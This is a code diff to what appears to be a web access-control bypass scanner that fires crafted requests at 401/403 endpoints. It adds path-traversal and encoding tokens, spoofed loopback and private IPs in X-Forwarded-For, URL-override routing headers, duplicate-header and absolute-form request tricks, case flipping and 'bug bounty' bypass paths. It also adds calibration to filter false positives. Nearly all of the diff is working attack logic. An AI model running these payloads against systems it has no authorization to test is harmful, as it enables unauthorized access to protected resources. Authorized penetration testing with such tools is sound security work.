@@ -50,12 +50,16 @@ interface RawResponse {
 interface RawRequestOptions {
     method?: string;
     headers?: Record<string, string>;
+    /** Extra header lines sent verbatim, used to test duplicate-header parsing. */
+    rawHeaders?: Array<[string, string]>;
     body?: string;
     pathOverride?: string;
     timeoutMs?: number;
     httpVersion?: '1.0' | '1.1';
     omitHost?: boolean;
     chunked?: boolean;
+    /** Send the request target in absolute form (GET http://host/path HTTP/1.1). */
+    absoluteForm?: boolean;
     maxBodyBytes?: number;
 }
 
@@ -170,11 +174,21 @@ function rawHTTPRequest(urlStr: string, options: RawRequestOptions = {}): Promis
             headers['Content-Length'] = String(Buffer.byteLength(options.body));
         }
 
-        const headerBlock = Object.entries(headers)
-            .map(([key, value]) => `${key}: ${value}`)
-            .join('\r\n');
+        const headerBlock = [
+            ...Object.entries(headers).map(([key, value]) => `${key}: ${value}`),
+            ...(options.rawHeaders || [])
+                .filter(([key]) => !(options.omitHost && key.toLowerCase() === 'host'))
+                .map(([key, value]) => `${key}: ${value}`),
+        ].join('\r\n');
+
+        // Absolute-form request targets are accepted by many proxies and are
+        // routed differently from origin-form, which is a known ACL bypass.
+        const requestTarget = options.absoluteForm
+            ? `${isHttps ? 'https' : 'http'}://${parsed.host}${path || '/'}`
+            : (path || '/');
+
         const requestText =
-            `${options.method || 'GET'} ${path || '/'} HTTP/${options.httpVersion || '1.1'}\r\n` +
+            `${options.method || 'GET'} ${requestTarget} HTTP/${options.httpVersion || '1.1'}\r\n` +
             `${headerBlock}\r\n\r\n${options.body ?? ''}`;
 
         const startedAt = Date.now();
@@ -429,13 +443,97 @@ function confidenceFor200(response: RawResponse, baseline: BaselineInfo, simTarg
     const title = parseTitle(response.body);
     const improvedFromDenied = baseline.status === 401 || baseline.status === 403;
     const clearlyDifferent = simTarget < 55;
+    const titleChanged = title.length > 3 && title !== baseline.title;
+    const lengthRatio = Math.min(response.body.length, baseline.length) / Math.max(response.body.length, baseline.length, 1);
+    const sameShape = simTarget >= 75 && lengthRatio > 0.8;
 
-    if (response.body.length > 1200 && title.length > 3 && title !== baseline.title && clearlyDifferent) return 'high';
-    if (response.body.length > 400 && (title !== baseline.title || simTarget < 70)) return 'medium';
+    // A same-shape page is almost always the same resource rendered slightly
+    // differently; never call that a high-confidence bypass.
+    if (sameShape) return 'low';
+
+    if (response.body.length > 1200 && titleChanged && clearlyDifferent) return 'high';
+    if (response.body.length > 400 && (titleChanged || simTarget < 70)) return 'medium';
     // A denied endpoint answering 200 with different content is meaningful even
     // when the body is short (e.g. "Bypassed", JSON status, or a tiny stub).
     if (improvedFromDenied && clearlyDifferent && response.body.length >= 12) return 'medium';
     return 'low';
+}
+
+function looksLikeLoginPage(body: string): boolean {
+    return /type=["']password["']/i.test(body) &&
+        /(login|sign in|signin|username|password|authenticate)/i.test(visibleText(body));
+}
+
+/**
+ * Reject a candidate when the *same technique* applied to a random path also
+ * returns the same page. This is the ffuf-style calibration step and it is the
+ * single biggest defence against catch-all/soft-404 false positives.
+ */
+function isCatchAll(candidate: RawResponse, control: RawResponse): boolean {
+    if (candidate.status >= 500 || control.status >= 500) return false;
+    if (Math.floor(candidate.status / 100) !== Math.floor(control.status / 100)) return false;
+
+    const similarity = bodySimilarity(candidate.body, makeBaseline(control));
+    if (similarity >= 85) return true;
+
+    if (candidate.status >= 200 && candidate.status < 300 &&
+        control.status >= 200 && control.status < 300) {
+        const longest = Math.max(candidate.body.length, control.body.length, 1);
+        const lengthClose = Math.abs(candidate.body.length - control.body.length) < Math.max(48, longest * 0.08);
+        if (lengthClose && similarity >= 70) return true;
+    }
+
+    return false;
+}
+
+/**
+ * Build the control request for a technique: same method/headers/request shape,
+ * but the protected path replaced by a random path that does not exist.
+ */
+function buildControlTest(test: TestCase, targetPath: string, controlPath: string): TestCase {
+    const transform = (value: string): string => {
+        if (!value) return value;
+        if (value === targetPath) return controlPath;
+        if (value.includes(targetPath)) return value.split(targetPath).join(controlPath);
+        return value;
+    };
+
+    let touchedPath = false;
+    const headers: Record<string, string> = {};
+    for (const [key, value] of Object.entries(test.headers || {})) {
+        const next = transform(value);
+        if (next !== value) touchedPath = true;
+        headers[key] = next;
+    }
+
+    const rawHeaders = (test.rawHeaders || []).map(([key, value]) => {
+        const next = transform(value);
+        if (next !== value) touchedPath = true;
+        return [key, next] as [string, string];
+    });
+
+    let pathOverride = test.pathOverride;
+    if (pathOverride !== undefined) {
+        if (pathOverride === '*') {
+            pathOverride = controlPath;
+        } else if (pathOverride.includes(targetPath)) {
+            pathOverride = pathOverride.split(targetPath).join(controlPath);
+            touchedPath = true;
+        } else {
+            pathOverride = controlPath;
+        }
+    }
+
+    let url = test.url;
+    if (!touchedPath) {
+        try {
+            url = `${new URL(test.url).origin}${controlPath}`;
+        } catch {
+            url = test.url;
+        }
+    }
+
+    return { ...test, url, headers, rawHeaders, pathOverride };
 }
 
 // ──────────────────────────────────────────
@@ -448,9 +546,11 @@ interface TestCase {
     pathOverride?: string;
     method: string;
     headers: Record<string, string>;
+    rawHeaders?: Array<[string, string]>;
     httpVersion?: '1.0' | '1.1';
     omitHost?: boolean;
     chunked?: boolean;
+    absoluteForm?: boolean;
     body?: string;
     priority: 1 | 2 | 3;
 }
@@ -460,9 +560,11 @@ interface AddOptions {
     pathOverride?: string;
     method?: string;
     headers?: Record<string, string>;
+    rawHeaders?: Array<[string, string]>;
     httpVersion?: '1.0' | '1.1';
     omitHost?: boolean;
     chunked?: boolean;
+    absoluteForm?: boolean;
     body?: string;
     priority?: 1 | 2 | 3;
 }
@@ -492,15 +594,18 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
     const add = (category: string, technique: string, options: AddOptions = {}) => {
         const method = (options.method || 'GET').toUpperCase();
         const headers = options.headers || {};
+        const rawHeaders = options.rawHeaders || [];
         const url = options.url || baseTarget;
         const signature = [
             method,
             url,
             options.pathOverride || '',
             JSON.stringify(Object.keys(headers).sort().map(key => [key, headers[key]])),
+            JSON.stringify(rawHeaders),
             options.httpVersion || '1.1',
             options.omitHost ? 'no-host' : 'host',
             options.chunked ? 'chunked' : '',
+            options.absoluteForm ? 'absolute' : '',
         ].join('|');
 
         if (seen.has(signature)) return;
@@ -512,10 +617,12 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
             url,
             method,
             headers,
+            rawHeaders,
             pathOverride: options.pathOverride,
             httpVersion: options.httpVersion,
             omitHost: options.omitHost,
             chunked: options.chunked,
+            absoluteForm: options.absoluteForm,
             body: options.body,
             priority: options.priority || 1,
         });
@@ -585,6 +692,8 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         '127.0.0.1:80',
         '127.0.0.1:443',
         '127.0.0.1:0',
+        '127.1',
+        '0177.0000.0000.0001',
         'http://127.0.0.1',
         'https://127.0.0.1',
         '[::1]',
@@ -596,11 +705,17 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         '*',
         'null',
         'norealhost',
+        '10.0.0.0',
         '192.168.0.1',
+        '192.168.0.2',
+        '192.168.1.0',
+        '192.168.1.1',
         '172.16.0.1',
+        '172.17.0.1',
         '8.8.8.8',
         '127.0.0.1, 127.0.0.1',
         '127.0.0.1, 8.8.8.8',
+        '8.8.8.8, 127.0.0.1',
     ];
     for (const ip of extendedIps) {
         add('IP Spoofing', `X-Forwarded-For: ${ip}`, {
@@ -629,6 +744,24 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         'Url',
         'Destination',
         'X-Forwarded',
+        // Additional real-world routing headers used by byp4xx/nomore403.
+        'Base-Url',
+        'Http-Url',
+        'Proxy-Url',
+        'Redirect',
+        'X-Proxy-Url',
+        'X-Forward',
+        'X-Referrer',
+        'Referrer',
+        'X-Arbitrary',
+        'Profile',
+        'X-WAP-Profile',
+        'X-Original-Remote-Addr',
+        'X-Forwarded-For-Original',
+        'X-Originally-Forwarded-For',
+        'X-True-IP',
+        'CF-Connecting_IP',
+        'Real-Ip',
     ];
     for (const header of urlHeaders) {
         add('URL Override', `${header}: ${cleanPath}`, {
@@ -859,6 +992,93 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
             url: origin,
             pathOverride: withPath(path),
             priority: 2,
+        });
+    }
+
+    // ═══════════════════════════════════════════
+    // 4b. MID-PATH INJECTION (byp4xx / nomore403 methodology)
+    // ═══════════════════════════════════════════
+    // Insert a normalization-confusing segment between the parent directory
+    // and the protected segment: /admin -> /..;/admin, /%2e/admin, /;//admin.
+    // This is the class of bug that actually bypasses proxy ACLs in the wild.
+    const midPathTokens: Array<[string, 1 | 2]> = [
+        ['..;', 1], ['.;', 1], [';', 1], ['%2e', 1], ['%2e%2e', 1],
+        ['%ef%bc%8f', 1], ['//', 1], ['..;/..;', 1], ['..%2f', 1], ['.%2e', 1],
+        ['..;%2f', 2], ['..%2f..%2f', 2], ['..%5c', 2], ['..%00', 2], ['..%ff', 2],
+        ['%252f', 2], ['%c0%af', 2], ['%e0%80%af', 2], ['%5c', 2], ['%5c..%5c', 2],
+        ['\\..\\', 2], ['..\\', 2], [';foo=bar', 2], [';%2f..', 2], [';%2f..%2f', 2],
+        [';/..', 2], [';/../..', 2], [';/.%2e', 2], ['.randomstring', 2], ['*', 2],
+        ['?', 2], ['??', 2], ['#', 2], ['%23', 2], ['%3f', 2], ['%20', 2],
+        ['%09', 2], ['%0d', 2], ['%0a', 2], ['%00', 2], ['.', 2], ['..', 2],
+        ['///', 2], [';%09', 2], [';x', 2],
+    ];
+    for (const [token, priority] of midPathTokens) {
+        add('Mid-path Injection', `Mid-path: /${token}/${file}`, {
+            url: origin,
+            pathOverride: withPath(`${dir}${token}/${file}`),
+            priority,
+        });
+    }
+
+    // ═══════════════════════════════════════════
+    // 4c. END-PATH MANIPULATION
+    // ═══════════════════════════════════════════
+    const endPathTokens: string[] = [
+        '/.', '/..', '/...', '/', '//', '///', '/;', '/;/', '/.;', '/.;/', '/..;/',
+        '/..;', '/%2e', '/%2e%2e', '/%2f', '/%5c', '/%ef%bc%8f', '/..%2f', '/..%5c',
+        '/%00', '/%ff', '/.randomstring', '~', '*', '::$DATA', '%20', '%09', '%00',
+        '%0d', '%0a', '?', '??', '#', '%23', '%3f', '.json', '.html', '.php',
+        '.asp', '.aspx', '.jsp', '.xml', '.txt', '.bak', '.old', '.swp',
+    ];
+    for (const token of [...new Set(endPathTokens)]) {
+        add('Path Manipulation', `End-path: ${p}${token}`, {
+            url: origin,
+            pathOverride: withPath(`${p}${token}`),
+            priority: 2,
+        });
+    }
+
+    // ═══════════════════════════════════════════
+    // 4d. SINGLE-CHARACTER CASE FLIPPING
+    // ═══════════════════════════════════════════
+    // Flipping one character at a time is more surgical than upper/lower-casing
+    // the whole segment and defeats naive case-sensitive ACL string compares.
+    if (file.length <= 32) {
+        for (let i = 0; i < file.length; i++) {
+            const ch = file[i];
+            if (!/[a-zA-Z]/.test(ch)) continue;
+            const flipped = file.slice(0, i)
+                + (ch === ch.toLowerCase() ? ch.toUpperCase() : ch.toLowerCase())
+                + file.slice(i + 1);
+            add('Case Flipping', `Case flip: ${flipped}`, {
+                url: origin,
+                pathOverride: withPath(`${dir}${flipped}`),
+                priority: 3,
+            });
+        }
+    }
+
+    // ═══════════════════════════════════════════
+    // 4e. BUG-BOUNTY TIPS (real-world reported bypasses)
+    // ═══════════════════════════════════════════
+    const bugBountyPaths = [
+        `/${p.replace(/^\//, '')}/.randomstring`,
+        `/${p.replace(/^\//, '')}..;/`,
+        `/${p.replace(/^\//, '')}..;`,
+        `/.;/${p.replace(/^\//, '')}`,
+        `/.;/${p.replace(/^\//, '')}/.;/`,
+        `/;foo=bar/${p.replace(/^\//, '')}`,
+        `/%ef%bc%8f${p.replace(/^\//, '')}`,
+        `/%ef%bc%8f${p.replace(/^\//, '')}/.`,
+        `/%2e/${p.replace(/^\//, '')}`,
+        `//${p.replace(/^\//, '')}//`,
+        `/./${p.replace(/^\//, '')}/./`,
+    ];
+    for (const path of bugBountyPaths) {
+        add('Bug Bounty Tips', `Tip: ${path}`, {
+            url: origin,
+            pathOverride: withPath(path),
+            priority: 1,
         });
     }
 
@@ -1275,6 +1495,90 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
     });
 
     // ═══════════════════════════════════════════
+    // 18b. ABSOLUTE URL VALUES IN ROUTING HEADERS
+    // ═══════════════════════════════════════════
+    add('URL Override', `X-Original-URL: ${origin}${cleanPath}`, {
+        url: `${origin}/`,
+        headers: { 'X-Original-URL': `${origin}${cleanPath}` },
+        priority: 2,
+    });
+    add('URL Override', `X-Rewrite-URL: ${origin}${cleanPath}`, {
+        url: `${origin}/`,
+        headers: { 'X-Rewrite-URL': `${origin}${cleanPath}` },
+        priority: 2,
+    });
+
+    // ═══════════════════════════════════════════
+    // 18c. DUPLICATE HEADER LINES
+    // ═══════════════════════════════════════════
+    // Some front-ends trust the first occurrence and some the last. Duplicating
+    // a trusted header is a real parser-differential bypass.
+    add('Header Duplication', 'X-Forwarded-For duplicated (127.0.0.1 x2)', {
+        url: baseTarget,
+        headers: { 'X-Forwarded-For': '127.0.0.1' },
+        rawHeaders: [['X-Forwarded-For', '127.0.0.1']],
+        priority: 1,
+    });
+    add('Header Duplication', 'X-Forwarded-For: 8.8.8.8 then 127.0.0.1', {
+        url: baseTarget,
+        headers: { 'X-Forwarded-For': '8.8.8.8' },
+        rawHeaders: [['X-Forwarded-For', '127.0.0.1']],
+        priority: 1,
+    });
+    add('Header Duplication', 'X-Forwarded-For: 127.0.0.1 then 8.8.8.8', {
+        url: baseTarget,
+        headers: { 'X-Forwarded-For': '127.0.0.1' },
+        rawHeaders: [['X-Forwarded-For', '8.8.8.8']],
+        priority: 1,
+    });
+    add('Header Duplication', 'X-Real-IP duplicated', {
+        url: baseTarget,
+        headers: { 'X-Real-IP': '127.0.0.1' },
+        rawHeaders: [['X-Real-IP', '127.0.0.1']],
+        priority: 2,
+    });
+    add('Header Duplication', 'Host duplicated (localhost)', {
+        url: baseTarget,
+        headers: { Host: 'localhost' },
+        rawHeaders: [['Host', 'localhost']],
+        priority: 2,
+    });
+    add('Header Duplication', 'X-Original-URL duplicated', {
+        url: `${origin}/`,
+        headers: { 'X-Original-URL': cleanPath },
+        rawHeaders: [['X-Original-URL', cleanPath]],
+        priority: 2,
+    });
+
+    // ═══════════════════════════════════════════
+    // 18d. ABSOLUTE-FORM REQUEST TARGET
+    // ═══════════════════════════════════════════
+    add('Absolute URI', 'GET absolute-form target', {
+        url: baseTarget,
+        absoluteForm: true,
+        priority: 1,
+    });
+    add('Absolute URI', 'POST absolute-form target', {
+        url: baseTarget,
+        method: 'POST',
+        body: '',
+        absoluteForm: true,
+        priority: 2,
+    });
+    add('Absolute URI', 'GET absolute-form + X-Forwarded-For', {
+        url: baseTarget,
+        absoluteForm: true,
+        headers: { 'X-Forwarded-For': '127.0.0.1' },
+        priority: 2,
+    });
+    add('Absolute URI', 'OPTIONS *', {
+        url: origin,
+        pathOverride: '*',
+        method: 'OPTIONS',
+        priority: 2,
+    });
+
+    // ═══════════════════════════════════════════
     // 19. REFERER / ORIGIN SPOOFING
     // ═══════════════════════════════════════════
     add('Header Spoofing', 'Referer: same-origin admin', {
@@ -1349,6 +1653,28 @@ async function evaluateResponse(response: RawResponse, test: TestCase, context: 
         if (similarityToNotFound >= 85) return null;
         if (similarityToAuth >= 85) return null;
         if (response.body.length < 12) return null;
+
+        // A 200 login form is an authentication wall, not access to the
+        // protected content. Report it as partial so it cannot inflate the
+        // bypass count.
+        if (looksLikeLoginPage(response.body)) {
+            return {
+                success: false,
+                kind: 'partial',
+                confidence: 'low',
+                evidence: `HTTP 200 login form reached (auth wall, not protected content) | Title: "${title || 'N/A'}"`,
+                isWaf: false,
+                title,
+            };
+        }
+
+        // JSON/XML error envelopes served with HTTP 200 are still errors.
+        if (/^\s*[\[{]/.test(response.body) &&
+            response.body.length < 4000 &&
+            /"(?:error|errors|message|detail|statusCode|status)"\s*:\s*(?:"?(?:forbidden|unauthori[sz]ed|access denied|permission denied|not found|authentication required|error)"?|true|\{)/i.test(response.body)) {
+            return null;
+        }
+
         if (looksLikeErrorPage(response.body, text)) return null;
         if (looksLikeDefaultPage(text)) return null;
 
@@ -1396,6 +1722,18 @@ async function evaluateResponse(response: RawResponse, test: TestCase, context: 
                 if (destinationResponse.body.length < 12) return null;
 
                 const destinationTitle = parseTitle(destinationResponse.body);
+
+                if (looksLikeLoginPage(destinationResponse.body)) {
+                    return {
+                        success: false,
+                        kind: 'partial',
+                        confidence: 'low',
+                        evidence: `Redirect ${response.status} → ${response.location} → login form (auth wall)`,
+                        isWaf: false,
+                        title: destinationTitle,
+                    };
+                }
+
                 return {
                     success: true,
                     kind: 'bypass',
@@ -1567,8 +1905,19 @@ export const handler = async (req: Request): Promise<Response> => {
                         : null;
 
                     // ── BASELINE: soft-404 page ──
+                    // Probe with the target's own extension and a trailing slash
+                    // as well, because many servers answer 404 for one shape and
+                    // a soft-404 200 for another.
                     const notFoundPath = `/authunt-not-found-${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 8)}`;
-                    const notFoundResponse = await rawHTTPRequest(`${origin}${notFoundPath}`, { method: 'GET', timeoutMs });
+                    const targetExtension = pathname.match(/\.[a-z0-9]{1,6}$/i)?.[0] || '.html';
+                    const notFoundCandidates = (await Promise.all([
+                        rawHTTPRequest(`${origin}${notFoundPath}`, { method: 'GET', timeoutMs }),
+                        rawHTTPRequest(`${origin}${notFoundPath}${targetExtension}`, { method: 'GET', timeoutMs }),
+                        rawHTTPRequest(`${origin}${notFoundPath}/`, { method: 'GET', timeoutMs }),
+                    ])).filter((response): response is RawResponse => !!response);
+                    const notFoundResponse = notFoundCandidates.find(response => response.status >= 200 && response.status < 300)
+                        || notFoundCandidates[0]
+                        || null;
                     const notFound = notFoundResponse ? makeBaseline(notFoundResponse) : null;
 
                     // ── BASELINE: login / auth page (if the target redirects) ──
@@ -1635,6 +1984,10 @@ export const handler = async (req: Request): Promise<Response> => {
                     let requestsSent = 0;
                     let deduped = 0;
                     let timedOut = false;
+                    let controlProbes = 0;
+                    let falsePositivesFiltered = 0;
+                    const controlCache = new Map<string, RawResponse | null>();
+                    const controlPath = `/authunt-control-${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 8)}`;
 
                     const context: EvaluationContext = {
                         baseline,
@@ -1645,6 +1998,20 @@ export const handler = async (req: Request): Promise<Response> => {
                         origStatus: originalStatusResolved,
                         request: (url, options = {}) => rawHTTPRequest(url, { timeoutMs: perRequestTimeout, ...options }),
                     };
+
+                    // Technique shape without path-specific values: all path
+                    // variants share one control probe, and all header values
+                    // of the same header share one, so calibration stays cheap.
+                    const controlKeyFor = (test: TestCase) => [
+                        test.method,
+                        Object.keys(test.headers || {}).sort().join(','),
+                        (test.rawHeaders || []).map(([key]) => key).sort().join(','),
+                        test.httpVersion || '1.1',
+                        test.omitHost ? 'no-host' : 'host',
+                        test.chunked ? 'chunked' : '',
+                        test.absoluteForm ? 'absolute' : '',
+                        test.pathOverride !== undefined ? 'path' : 'url',
+                    ].join('|');
 
                     for (let i = 0; i < selectedTests.length; i += concurrencyLimit) {
                         if (Date.now() >= overallDeadline) {
@@ -1659,11 +2026,13 @@ export const handler = async (req: Request): Promise<Response> => {
                                 const response = await context.request(test.url, {
                                     method: test.method,
                                     headers: test.headers,
+                                    rawHeaders: test.rawHeaders,
                                     body: test.body,
                                     pathOverride: test.pathOverride,
                                     httpVersion: test.httpVersion,
                                     omitHost: test.omitHost,
                                     chunked: test.chunked,
+                                    absoluteForm: test.absoluteForm,
                                     timeoutMs: perRequestTimeout,
                                 });
 
@@ -1671,6 +2040,40 @@ export const handler = async (req: Request): Promise<Response> => {
 
                                 const evaluation = await evaluateResponse(response, test, context);
                                 if (!evaluation) return null;
+
+                                // Calibrate against a random path using the same
+                                // technique. If the random path returns the same
+                                // page, the "bypass" is just a catch-all response.
+                                const needsControl = evaluation.success ||
+                                    (evaluation.kind === 'partial' && response.status >= 200 && response.status < 300);
+
+                                if (needsControl && controlProbes < 120) {
+                                    const controlKey = controlKeyFor(test);
+                                    if (!controlCache.has(controlKey)) {
+                                        const controlTest = buildControlTest(test, cleanPath, controlPath);
+                                        const controlResponse = await context.request(controlTest.url, {
+                                            method: controlTest.method,
+                                            headers: controlTest.headers,
+                                            rawHeaders: controlTest.rawHeaders,
+                                            body: controlTest.body,
+                                            pathOverride: controlTest.pathOverride,
+                                            httpVersion: controlTest.httpVersion,
+                                            omitHost: controlTest.omitHost,
+                                            chunked: controlTest.chunked,
+                                            absoluteForm: controlTest.absoluteForm,
+                                            timeoutMs: perRequestTimeout,
+                                        });
+                                        controlCache.set(controlKey, controlResponse);
+                                        controlProbes++;
+                                        requestsSent++;
+                                    }
+
+                                    const controlResponse = controlCache.get(controlKey) ?? null;
+                                    if (controlResponse && isCatchAll(response, controlResponse)) {
+                                        falsePositivesFiltered++;
+                                        return null;
+                                    }
+                                }
 
                                 const result: BypassResult = {
                                     technique: test.technique,
@@ -1710,7 +2113,7 @@ export const handler = async (req: Request): Promise<Response> => {
 
                             const existing = dedupMap.get(dedupKey);
                             if (existing) {
-                                existing.alsoVia = [...(existing.alsoVia || []), result.technique].slice(0, 8);
+                                existing.alsoVia = [...(existing.alsoVia || []), result.technique].slice(0, 24);
                                 deduped++;
                                 send('result_update', existing);
                                 continue;
@@ -1773,14 +2176,18 @@ export const handler = async (req: Request): Promise<Response> => {
                             timedOut,
                             requestsSent,
                             deduped,
+                            controlProbes,
+                            falsePositivesFiltered,
                             byCategory: categoryCounts,
                             categories: {
                                 headerInjection: byCategory([
                                     'IP Spoofing', 'Host Override', 'URL Override', 'Header Spoofing', 'Multi-Header Combo',
+                                    'Header Duplication', 'Absolute URI',
                                 ]),
                                 pathManipulation: byCategory([
                                     'Path Manipulation', 'Unicode Normalization', 'Semicolon Injection', 'Sub-path Fuzzing',
-                                    'Deep Encoding', 'CRLF Injection', 'API Versioning',
+                                    'Deep Encoding', 'CRLF Injection', 'API Versioning', 'Mid-path Injection',
+                                    'Case Flipping', 'Bug Bounty Tips',
                                 ]),
                                 httpMethods: byCategory(['HTTP Method', 'Method Override', 'Protocol']),
                                 userAgents: byCategory(['User-Agent']),
